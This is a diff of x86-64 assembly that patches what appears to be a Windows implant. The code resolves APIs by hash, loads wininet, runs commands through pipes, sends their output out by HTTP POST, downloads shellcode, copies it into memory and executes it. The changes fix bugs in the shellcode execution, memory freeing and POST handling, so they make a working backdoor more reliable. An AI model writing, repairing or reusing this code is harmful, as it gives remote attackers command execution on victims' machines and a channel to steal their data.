@@ -65,24 +65,9 @@ search_kernel32:
     mov [rbp - 64], rax
 
     mov rcx, r12
-    mov r8d, 0xefe297c0
+    mov r8d, 0x030633ac
     call lookup_api
     mov [rbp - 192], rax
-
-    mov rcx, r12
-    mov r8d, 0xe454dfed
-    call lookup_api
-    mov [rbp - 200], rax
-
-    mov rcx, r12
-    mov r8d, 0xd53992a4
-    call lookup_api
-    mov [rbp - 208], rax
-
-    mov rcx, r12
-    mov r8d, 0x2a523c0a
-    call lookup_api
-    mov [rbp - 216], rax
 
 load_wininet:
     mov rax, 0x2e74656e696e6977
@@ -333,7 +318,7 @@ copy_command:
     add rsp, 80
 
     test eax, eax
-    jz cleanup_pipes
+    jz cleanup_pipes_full
 
     mov rcx, [rbp - 144]
     sub rsp, 32
@@ -382,10 +367,13 @@ read_done:
     call [rbp - 24]
     add rsp, 32
 
-    cmp qword ptr [rbp - 152], 0
-    je cleanup_pipes
-
     jmp send_output
+
+cleanup_pipes_full:
+    mov rcx, [rbp - 144]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
 
 cleanup_pipes:
     mov rcx, [rbp - 136]
@@ -443,10 +431,15 @@ send_post_request:
     mov rcx, [rbp - 168]
     xor rdx, rdx
     xor r8, r8
-    lea r9, [rbp - 6144]
-
-    sub rsp, 48
     mov rax, [rbp - 152]
+    test rax, rax
+    jnz post_body_ptr
+    xor r9, r9
+    jmp post_send
+post_body_ptr:
+    lea r9, [rbp - 6144]
+post_send:
+    sub rsp, 48
     mov qword ptr [rsp + 32], rax
     call [rbp - 96]
     add rsp, 48
@@ -470,13 +463,22 @@ execute_shellcode:
     test rax, rax
     jz close_get_request
 
+    mov [rbp - 176], rax
     mov rdi, rax
     lea rsi, [rbp - 2048]
     mov rcx, r12
     rep movsb
 
-    sub rdi, r12
+    mov rdi, [rbp - 176]
     call rdi
+
+    mov rcx, [rbp - 176]
+    xor rdx, rdx
+    mov r8, 0x8000
+    sub rsp, 32
+    call [rbp - 192]
+    add rsp, 32
+
     jmp close_get_request
 
 close_get_request:
